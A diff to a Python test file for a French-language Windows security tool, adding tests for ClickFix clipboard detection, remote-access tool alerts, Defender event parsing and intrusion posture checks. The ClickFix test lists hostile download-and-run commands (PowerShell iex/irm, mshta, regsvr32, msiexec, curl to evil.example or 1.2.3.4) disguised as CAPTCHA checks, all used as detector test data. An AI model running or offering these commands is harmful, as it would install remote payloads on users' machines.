@@ -310,6 +310,8 @@ def _good_raw():
         "uac": {"lua": 1, "admin": 5, "user": 3, "secure": 1}, "user_is_admin": False, "smartscreen": "Warn",
         "wu_last": "2026-12-20T10:00:00Z", "reboot_pending": False, "dns_mode": "protective",
         "software": {"count": 0, "names": []},
+        "rdp_deny": 1, "ra_allow": 0, "listen": [{"port": 135, "name": "svchost"}], "lockout": "10",
+        "hosts": [], "proxy": {"enable": 0, "server": "", "pac": ""}, "winhttp": "Direct access (no proxy server).",
     }
 
 
@@ -319,7 +321,7 @@ def test_posture_all_good():
     rep = p.evaluate(_good_raw(), datetime(2027, 1, 1, tzinfo=timezone.utc))
     assert [c.id for c in rep.checks] == list(p.ORDER)
     assert all(c.status == p.OK for c in rep.checks), [(c.id, c.status, c.detail) for c in rep.checks if c.status != p.OK]
-    assert rep.score == (12, 12)
+    assert rep.score == (15, 15)
 
 
 def test_posture_problems_detected():
@@ -335,7 +337,7 @@ def test_posture_problems_detected():
     rep = p.evaluate(raw, datetime(2027, 1, 1, tzinfo=timezone.utc))
     st = {c.id: c.status for c in rep.checks}
     assert st == {"defender": p.WARN, "updates": p.BAD, "software": p.WARN, "firewall": p.BAD, "uac": p.WARN, "account": p.WARN,
-                  "hvci": p.BAD, "lsa": p.WARN, "secureboot": p.BAD, "bitlocker": p.BAD, "smartscreen": p.BAD,
+                  "remote": p.OK, "lockout": p.OK, "hijack": p.OK, "hvci": p.BAD, "lsa": p.WARN, "secureboot": p.BAD, "bitlocker": p.BAD, "smartscreen": p.BAD,
                   "dns": p.WARN}
     assert "public" in rep.get("firewall").detail and rep.get("firewall").action == "firewall"
     assert rep.get("bitlocker").action == "open:ms-settings:deviceencryption"      # Windows Famille
@@ -359,7 +361,7 @@ def test_posture_special_cases():
     assert p.evaluate({"uac": {"lua": 0}}, now).get("uac").status == p.BAD
     empty = p.evaluate({}, now)
     assert empty.get("secureboot").status == p.UNKNOWN and empty.get("software").status == p.UNKNOWN
-    assert empty.score[1] < 12   # inconnu : hors du score
+    assert empty.score[1] < 15   # inconnu : hors du score
 
 
 def test_posture_regressions_and_alert_closing():
@@ -587,10 +589,10 @@ def test_weekly_report_content():
     d = report.collect(_t.time() - 7 * 86400, _t.time() + 1)
     assert d["analyses"]["total"] == 2 and d["analyses"]["malveillant"] == 1
     assert len(d["alerts"]) == 1 and d["alerts"][0]["verdict"] == "malveillant"
-    assert len(d["usb"]) == 1 and d["posture"]["score"] == (12, 12)
+    assert len(d["usb"]) == 1 and d["posture"]["score"] == (15, 15)
     assert report.headline(d)[0].startswith("Semaine agitée")
     html_text = report.render_html(d)
-    for part in ("Bilan de sécurité : 12 / 12", "facture.pdf.exe", "Clés USB", "7-Zip", "Réseau"):
+    for part in ("Bilan de sécurité : 15 / 15", "facture.pdf.exe", "Clés USB", "7-Zip", "Réseau"):
         assert part in html_text, part
     assert "<script" not in html_text
     # Une semaine vide reste lisible
@@ -610,10 +612,10 @@ def test_report_software_point_is_fresh():
     d = {"posture": {"score": rep.score, "issues": [c.to_dict() for c in rep.checks if c.status != p.OK]},
          "software_pending": [{"name": "B", "version": "1", "available": "2"}]}
     report._refresh_software_check(d)
-    assert d["posture"]["score"] == (11, 12) and "1 logiciel à mettre à jour" in d["posture"]["issues"][0]["detail"]
+    assert d["posture"]["score"] == (14, 15) and "1 logiciel à mettre à jour" in d["posture"]["issues"][0]["detail"]
     d["software_pending"] = []
     report._refresh_software_check(d)
-    assert d["posture"]["score"] == (12, 12) and d["posture"]["issues"] == []
+    assert d["posture"]["score"] == (15, 15) and d["posture"]["issues"] == []
 
 
 def test_network_trusts_own_install_dir(monkeypatch):
@@ -657,3 +659,123 @@ def test_burn_runonce_trusted():
     assert not user.trusted_location                                           # écrit sans droits admin : signalé
     other = persistence.Entry("run|z", "run", "{x}", r'"C:\ProgramData\Package Cache\{x}\setup.exe"', loc, "machine")
     assert not other.trusted_location
+
+
+
+# ---------------------------------------------------------------- 1.9 : anti-intrusion
+def test_clickfix_detection():
+    from saintlambert.clipguard import check
+    bad = [
+        'powershell -w hidden -c "iex (irm https://evil.example/a.ps1)" # ✅ I am not a robot - reCAPTCHA ID: 2165',
+        'powershell -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAEkAbgB2AG8AawBlAC0AVwBlAGIAUgBlAHEAdQBlAHMAdAA=',
+        'mshta https://evil.example/verify.hta # Cloudflare Verification',
+        'cmd /c curl -s http://1.2.3.4/x.bat -o %TEMP%\\x.bat && %TEMP%\\x.bat',
+        'irm https://evil.example/install.ps1 | iex',
+        'regsvr32 /s /n /u /i:http://evil.example/file.sct scrobj.dll',
+        'msiexec /q /i https://evil.example/setup.msi',
+        "powershell -c $u='ht'+'tps://x.y/z';iex(New-Object Net.WebClient).DownloadString($u) # Je ne suis pas un robot",
+        'pwsh -c "Start-Process calc" # Vérification humaine Cloudflare',
+    ]
+    good = [
+        '& "C:\\Program Files\\Saint-Lambert\\saintlambert-cli.exe" posture',
+        'git add . ; git commit -m "Saint-Lambert 1.8.1" ; git tag v1.8.1 ; git push origin main v1.8.1',
+        'winget install -e --id Intel.IntelDriverAndSupportAssistant',
+        'Invoke-WebRequest https://example.com/file.zip -OutFile file.zip',
+        'https://github.com/Dide300/saint-lambert/releases/latest',
+        "Bonjour, vérification faite, voici le lien : https://www.youtube.com/watch?v=abc",
+        "",
+    ]
+    for b in bad:
+        assert check(b).dangerous, b
+    for g in good:
+        assert not check(g).dangerous, g
+
+
+def test_runmru_watcher():
+    from saintlambert.clipguard import RunWatcher
+    w = RunWatcher(initial={"a": "notepad", "b": "cmd"})
+    assert w.poll({"a": "notepad", "b": "cmd"}) == []
+    hits = w.poll({"a": "powershell -w hidden -c iex(irm https://x.y/z)", "b": "cmd"})
+    assert len(hits) == 1 and hits[0][0].dangerous
+    assert w.poll({"a": "powershell -w hidden -c iex(irm https://x.y/z)", "b": "cmd"}) == []   # déjà signalé
+
+
+def test_rmm_detection():
+    from saintlambert import rmm_watch as r
+    procs = {10: "explorer.exe", 20: "AnyDesk.exe", 21: "AnyDesk.exe", 30: "quickassist.exe", 40: "chrome.exe"}
+    w = r.Watcher()
+    first = w.poll(procs)
+    assert sorted(s.tool for s in first) == ["AnyDesk", "Assistance rapide (Microsoft)"]   # une alerte par outil
+    assert w.poll(procs) == []                                                             # déjà signalés
+    assert [s.tool for s in w.poll({**procs, 50: "TeamViewer.exe"})] == ["TeamViewer"]
+    assert r.detect({1: "rustdesk.exe"}, allowed=["RustDesk"]) == []                       # autorisé par vous
+
+
+def test_defender_events_interpretation():
+    from saintlambert import defender_watch as d
+    excl = d.Event(1, 5007, "2027-01-02 10:00:00",
+                   "Microsoft Defender Antivirus Configuration has changed.\n Old value: \n New value: "
+                   "HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Paths\\C:\\Users\\Asus\\AppData\\Roaming\\x = 0x0")
+    f = d.interpret(excl)
+    assert f.kind == "exclusion" and f.data["item"] == "C:\\Users\\Asus\\AppData\\Roaming\\x" and f.data["type"] == "Paths"
+    fr = d.Event(2, 5007, "", "La configuration a changé.\n Ancienne valeur : \n Nouvelle valeur : "
+                              "HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Real-Time Protection\\DisableRealtimeMonitoring = 0x1")
+    assert d.interpret(fr).kind == "protection_off"
+    back_on = d.Event(3, 5007, "", "Old value: x\n New value: HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Real-Time "
+                                   "Protection\\DisableRealtimeMonitoring = 0x0")
+    assert d.interpret(back_on) is None                                  # réactivation : rien à signaler
+    removed = d.Event(4, 5007, "", "Old value: HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Paths\\C:\\x = 0x0\n"
+                                   " New value: ")
+    assert d.interpret(removed) is None                                  # exclusion retirée : rien à signaler
+    asr = d.Event(5, 5007, "", "New value: HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Windows Defender "
+                               "Exploit Guard\\ASR\\Rules\\d4f940ab-401b-4efc-aadc-ad5f3c50688a = 0x0")
+    assert d.interpret(asr).kind == "protection_off"
+    det = d.Event(6, 1116, "", "Microsoft Defender Antivirus has detected malware.\n Name: Trojan:Win32/Wacatac.B!ml\n"
+                               " Path: file:_C:\\Users\\Asus\\Downloads\\x.exe\n Action: Quarantine")
+    f = d.interpret(det)
+    assert f.kind == "detection" and f.data["name"] == "Trojan:Win32/Wacatac.B!ml" and f.data["path"].startswith("C:\\Users")
+    assert d.interpret(d.Event(7, 5013, "", "Tamper protection blocked a change.")).kind == "tamper_blocked"
+    assert d.interpret(d.Event(8, 1123, "", "Path: C:\\Users\\Asus\\Documents\\a.docx")).kind == "blocked"
+
+
+def test_defender_own_changes_ignored(monkeypatch):
+    from saintlambert import defender_watch as d
+    d.STATE_FILE.unlink(missing_ok=True)
+    d.OWN_MARK.unlink(missing_ok=True)
+    ev = d.Event(10, 5007, "2999-01-01 00:00:00", "New value: HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\"
+                                                  "Exclusions\\Processes\\ollama.exe = 0x0")
+    monkeypatch.setattr(d, "read_events", lambda after_record=0, since_hours=48: [ev] if after_record < 10 else [])
+    assert d.poll() == []                          # premier passage : simple repère
+    d.STATE_FILE.unlink()
+    monkeypatch.setattr(d, "read_events", lambda after_record=0, since_hours=48: [])
+    d.poll()                                       # repère posé, aucun événement
+    monkeypatch.setattr(d, "read_events", lambda after_record=0, since_hours=48: [ev])
+    assert [f.kind for _, f in d.poll()] == ["exclusion"]
+    d.STATE_FILE.unlink(); d.poll()
+    d.mark_own_change()                            # Saint-Lambert vient de modifier Defender lui-même
+    assert d.poll() == []
+
+
+def test_posture_intrusion_points():
+    from saintlambert import posture as p
+    raw = _good_raw()
+    raw.update({"rdp_deny": 0})
+    assert p.evaluate(raw).get("remote").status == p.BAD and p.evaluate(raw).get("remote").action == "remote"
+    raw.update({"rdp_deny": 1, "ra_allow": 1})
+    assert p.evaluate(raw).get("remote").status == p.WARN
+    raw.update({"ra_allow": 0, "listen": [{"port": 5900, "name": "winvnc"}, {"port": 8000, "name": "python"}]})
+    r = p.evaluate(raw).get("remote")
+    assert r.status == p.BAD and "VNC" in r.detail
+    raw.update({"listen": [{"port": 8000, "name": "python"}, {"port": 49665, "name": "wininit"}]})
+    r = p.evaluate(raw).get("remote")
+    assert r.status == p.OK and "python (8000)" in r.detail
+    assert p.evaluate({**_good_raw(), "lockout": "Jamais"}).get("lockout").status == p.WARN
+    assert p.evaluate({**_good_raw(), "lockout": "Never"}).get("lockout").action == "lockout"
+    h = lambda **kw: p.evaluate({**_good_raw(), **kw}).get("hijack")
+    assert h(hosts=["127.0.0.1 localhost", "192.168.65.2 host.docker.internal"]).status == p.OK
+    assert h(hosts=["0.0.0.0 ads.example.com", "0.0.0.0 tracker.example"]).status == p.OK          # blocage volontaire
+    assert h(hosts=["45.9.1.2 www.belfius.be"]).status == p.BAD                                  # banque redirigée
+    assert h(hosts=["10.0.0.5 monserveur.example"]).status == p.WARN
+    assert h(proxy={"enable": 1, "server": "127.0.0.1:8888", "pac": ""}).status == p.WARN
+    assert h(winhttp="Serveur(s) proxy : 10.0.0.1:3128").status == p.WARN
+    assert h(winhttp="Paramètres actuels du proxy WinHTTP : Accès direct (aucun serveur proxy).").status == p.OK
